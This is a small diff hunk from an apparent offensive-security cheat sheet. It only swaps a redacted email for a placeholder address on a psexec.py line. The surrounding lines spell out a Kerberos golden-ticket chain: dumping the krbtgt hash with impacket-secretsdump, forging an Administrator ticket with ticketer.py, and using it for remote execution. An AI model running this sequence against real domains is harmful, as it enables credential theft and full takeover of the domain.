@@ -183,7 +183,7 @@ Get-WmiEvent -Name WmiBackdoor | Remove-WmiObject
 impacket-secretsdump DOMAIN/admin:PASS@DC_IP -just-dc-user krbtgt
 ticketer.py -nthash KRBTGT_HASH -domain-sid S-1-5-21-xxx -domain domain.local Administrator
 export KRB5CCNAME=Administrator.ccache
-psexec.py -k -no-pass domain.local/<EMAIL-REDACTED>
+psexec.py -k -no-pass domain.local/user@example.com
 ```
 
 ```powershell
